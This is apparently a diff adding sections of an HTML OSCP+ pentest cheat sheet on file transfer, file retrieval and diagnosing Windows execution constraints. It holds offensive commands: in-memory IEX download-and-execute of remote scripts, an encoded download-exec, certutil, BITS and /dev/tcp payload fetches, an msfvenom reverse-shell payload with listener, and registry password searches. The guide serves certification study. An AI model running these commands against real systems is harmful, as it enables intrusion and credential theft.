+# Method 3: In-memory (NO DISK WRITE) — riskiest transfer in this file:
+# verify the script's hash on Kali FIRST; IEX runs unverified remote code otherwise.
+IEX(New-Object Net.WebClient).DownloadString("http://$LHOST/script.ps1")
+# Method 4: Encoded download+exec — ONE self-contained block: paste all three
+# lines into ONE PowerShell session; $c is set in this block, so re-running
+# it in a fresh shell cannot lose the value (the old form used a $c set in an
+# earlier step, and a bare placeholder here). Run the -enc line from the same
+# session that set $c/$b64 — from cmd, $b64 does not exist.
+$c = "IEX (New-Object Net.WebClient).DownloadString('http://$LHOST/script.ps1')"
+$b64 = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($c))
+powershell -enc $b64
+
+# ── CMD BUILT-INS ──
+# Certutil (clean the cache afterwards):
+certutil.exe -urlcache -split -f "http://$LHOST/file.exe" C:\Users\Public\file.exe
+Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256
+certutil.exe -urlcache -delete
+# BITS — prefer Start-BitsTransfer (bitsadmin is deprecated); unique job name:
+Start-BitsTransfer -Source "http://$LHOST/file.exe" -Destination "C:\Users\Public\file.exe"
+Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256
+# curl (Win10+):
+curl.exe http://$LHOST/file.exe -o C:\Users\Public\file.exe
+Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256
+# From SMB — start the §15.1 SMB server FIRST, then copy:
+copy \\$LHOST\share\file.exe C:\Users\Public\file.exe
+Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256
+
+# ── BASE64 (no network needed) ──
+# SIZE GATE: only for files under ~200 KB — check `wc -c file.exe` on Kali first.
+# A multi-MB binary becomes a multi-MB paste that exceeds PowerShell/command-line
+# limits and silently truncates. Verify length + hash after writing.
+# Attacker:
+wc -c file.exe
+base64 -w 0 file.exe; echo
+# Target (PowerShell):
+$b = "PASTE_BASE64_HERE"
+$b.Length   # sanity check against the Kali-side base64 length
+[IO.File]::WriteAllBytes("C:\Users\Public\file.exe",[Convert]::FromBase64String($b))
+Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256
+</code></pre>
+</details>
+<details id="ref-15-3-download-on-linux-every-method">
+<summary>🐧 15.3 Download on Linux --- Every Method</summary>
+<p><code>[TRANSFER:LINUX]</code></p>
+<pre class="ref-code"><code class="language-bash"># VERIFY AFTER EVERY METHOD: run `sha256sum file` on Kali first and record the
+# hash; on the target run `sha256sum /tmp/file` and compare before executing.
+wget http://$LHOST/file -O /tmp/file
+curl http://$LHOST/file -o /tmp/file
+# Do NOT use curl -sk (it disables the only integrity check HTTPS provides).
+# Only against your own §15.1 server, and only with a hash check afterwards:
+#   curl -k https://$LHOST:8443/file -o /tmp/file
+sha256sum /tmp/file
+
+# /dev/tcp (bash built-in — no tools needed!):
+# Header-aware strip: cut at the first blank line, never assume a fixed header count
+# (the old `tail -n +7` corrupts a binary whenever the server sends extra headers).
+exec 3&lt;&gt;/dev/tcp/$LHOST/8080
+printf "GET /file HTTP/1.0\r\nHost: $LHOST\r\n\r\n" &gt;&amp;3
+awk 'BEGIN{f=0} /^\r?$/{if(!f){f=1;next}} f{print}' &lt;&amp;3 &gt; /tmp/file
+exec 3&gt;&amp;-
+sha256sum /tmp/file
+
+# Python (urlretrieve was removed in Python 3.13 — use urlopen):
+python3 -c "import urllib.request; open('/tmp/file','wb').write(urllib.request.urlopen('http://$LHOST/file').read())"
+sha256sum /tmp/file
+
+# SCP (if SSH access):
+REMOTE_PATH='<path-on-remote-host>'  # e.g. /home/user/file — set this first, the scp lines below use it
+scp "$USER@$LHOST:$REMOTE_PATH" /tmp/file
+# With a key: the key must be mode 600 first:
+chmod 600 key
+scp -i key "$USER@$LHOST:$REMOTE_PATH" /tmp/file
+sha256sum /tmp/file
+</code></pre>
+</details>
+<details id="ref-15-4-exfiltration-get-files-back-to-kali">
+<summary>📤 15.4 Necessary File Retrieval --- RULE-SENSITIVE</summary>
+<div class="privacy" style="margin:10px 0"><strong>Current OSCP+ rule:</strong> do not download applications, files, or source code from the exam environment to your local machine unless the file is necessary to compromise the target. Delete the local copy after completing the objective. Prefer reading/searching the file in place first.</div>
+<pre class="ref-code"><code class="language-bash"># 1) FIRST: inspect remotely/in-place whenever possible
+sed -n '1,160p' <config-path-on-target>  # replace with the real path from your recon — never paste a literal /path/to/*
+grep -RniE 'pass|secret|token|key|jdbc|connection' <app-path-on-target> 2&gt;/dev/null
+
+# 2) ONLY IF THE EXACT FILE IS NECESSARY FOR THE COMPROMISE:
+# Record the TARGET-side hash BEFORE transfer, then compare after — a hash
+# with no reference value proves nothing:
+#   on the target: sha256sum /absolute/path/to/NECESSARY_FILE   (Linux)
+#   on the target: Get-FileHash C:\absolute\path\NECESSARY_FILE -Algorithm SHA256   (Windows)
+# Kali -&gt; retrieve ONE justified Linux file
+mkdir -p loot/necessary
+scp "$USER@$TARGET:/absolute/path/to/NECESSARY_FILE" loot/necessary/
+sha256sum loot/necessary/NECESSARY_FILE   # must match the target-side hash recorded above
+
+# Windows / Evil-WinRM -&gt; retrieve ONE justified file
+# (local path uses forward slashes — backslashes fail/land in the wrong place on Kali):
+download C:\absolute\path\NECESSARY_FILE loot/necessary/NECESSARY_FILE
+
+# Record WHY the local copy was necessary and which target it came from.
+# After the objective is complete, delete the local exam-environment copy:
+rm -f loot/necessary/NECESSARY_FILE
+ls loot/necessary/   # verify the copy is actually gone
+</code></pre>
+<p><strong>Do not use this as a collection/exfiltration checklist.</strong> Avoid recursive home/profile/share downloads, bulk archives, database dumps, or “grab everything and grep later” behavior. Retrieve the minimum exact artifact only when it is necessary for the compromise.</p>
+</details>
+<hr/>
+<h2 id="ref-16-execution-constraints-defensive-friction">16. EXECUTION CONSTRAINTS &amp; DEFENSIVE FRICTION</h2>
+<p><strong>Goal:</strong> determine <em>why</em> an otherwise valid action failed, then choose the smallest compatible path. Do not make “disable Defender / bypass AMSI” the default hypothesis. If you already have Administrator/SYSTEM, bank evidence before changing host security state.</p>
+<details id="ref-16-1-disable-bypass-windows-defender">
+<summary>🧭 16.1 Diagnose the constraint before changing anything</summary>
+<pre class="ref-code"><code class="language-powershell"># Identity / architecture / PowerShell mode
+whoami /all
+[Environment]::Is64BitProcess
+$PSVersionTable
+$ExecutionContext.SessionState.LanguageMode
+Get-ExecutionPolicy -List
+
+# Defensive state — READ ONLY
+Get-MpComputerStatus | Select-Object AMServiceEnabled,AntivirusEnabled,RealTimeProtectionEnabled,BehaviorMonitorEnabled
+Get-AppLockerPolicy -Effective | Select-Object -ExpandProperty RuleCollections   # requires admin — if it errors, skip it and use whoami /priv + $ExecutionContext.SessionState.LanguageMode instead
+
+# Available interpreters / transfer helpers
+where.exe powershell
+where.exe pwsh
+where.exe cmd
+where.exe certutil
+where.exe curl
+where.exe bitsadmin
+Get-Command powershell,pwsh,cmd,certutil,curl -ErrorAction SilentlyContinue</code></pre>
+<p><strong>Classify first:</strong> execution policy, Constrained Language/AppLocker/WDAC, AMSI/Defender detection, wrong architecture, filesystem ACL, missing interpreter, transfer failure, or simply a bad command. Preserve the exact error text.</p>
+</details>
+<details id="ref-16-2-amsi-bypass">
+<summary>🧰 16.2 Smallest fallback path</summary>
+<pre class="ref-code"><code class="language-powershell"># ExecutionPolicy is not the same as Defender/AMSI. For a script already transferred:
+powershell.exe -NoProfile -ExecutionPolicy Bypass -File .\script.ps1
+
+# Native/manual fallbacks
+whoami /all
+sc query
+# Scoped: query ONE task/service at a time — the full verbose dump floods the
+# screen and takes minutes. If a dump runs past 60 s, Ctrl-C and scope it.
+schtasks /query /tn &lt;task-name-from-a-listing&gt; /fo LIST /v
+cmdkey /list
+netstat -ano
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
+reg query "HKLM\SYSTEM\CurrentControlSet\Services\&lt;service-name-from-sc-query&gt;" /v ImagePath
+
+# Confirm architecture (WMIC is deprecated/absent on newer Windows — do not use it):
+Get-CimInstance Win32_OperatingSystem | Select-Object OSArchitecture
+$env:PROCESSOR_ARCHITECTURE</code></pre>
+<p><strong>Preference order:</strong> native/manual check → alternate already-present interpreter/client → architecture-correct binary → only then a narrowly justified, reversible state change. Record the original state and reason for any mutation.</p>
+</details>
+<details id="ref-16-3-payload-obfuscation-techniques">
+<summary>🧪 16.3 Payload / shell troubleshooting without “evasion roulette”</summary>
+<pre class="ref-code"><code class="language-bash"># Verify boring failure modes first ($LHOST/$LPORT/$TARGET are defined in §14.0)
+file payload.exe
+sha256sum payload.exe
+python3 -m http.server 8000 --bind "$LHOST" --directory .
+ss -lntp | grep ":$LPORT"
+ip route get $TARGET
+
+# Preferred general Windows command-shell payload; use x64-specific only when required.
+msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f exe -o shell.exe
+# The payload goes nowhere without a listener — start the handler BEFORE delivery:
+#   msfconsole -x "use exploit/multi/handler; set payload windows/shell_reverse_tcp; set LHOST $LHOST; set LPORT $LPORT; run"
+#   (or: nc -lvnp $LPORT)
+# Verify the handler is listening before delivering the payload:
+ss -lntp | grep ":$LPORT" || echo "NO HANDLER LISTENING — do not deliver shell.exe yet"</code></pre>
+<p>If a payload is removed or blocked, capture the exact symptom and reconsider the delivery/execution primitive. Repacking, encoder chains, memory patches and broad security-control disabling are poor default exam-time debugging strategies.</p>
+</details>
+<details id="ref-16-4-constrained-language-mode-bypass">
+<summary>🔒 16.4 Constrained PowerShell — prove it, then pivot tools</summary>
+<pre class="ref-code"><code class="language-powershell">$ExecutionContext.SessionState.LanguageMode
+Get-ExecutionPolicy -List
+Get-AppLockerPolicy -Effective | Select-Object -ExpandProperty RuleCollections   # requires admin — if it errors, skip it and use whoami /priv + $ExecutionContext.SessionState.LanguageMode instead
+
+whoami /priv
+whoami /groups
+net user
+net localgroup administrators
+sc qc &lt;SERVICE&gt;
+# Scoped: whole-hive recursive searches take minutes and flood the screen.
+# Query one named task/key first; if a search runs past 60 s, Ctrl-C and scope it.
+schtasks /query /tn &lt;task-name-from-a-listing&gt; /fo LIST /v
+reg query HKCU\SOFTWARE /f password /t REG_SZ /s
+reg query HKLM\SOFTWARE /f password /t REG_SZ /s</code></pre>
+<p>Do not assume “PowerShell failed” means “find an AMSI bypass.” First decide whether you need PowerShell at all.</p>
+</details>
+<hr/>
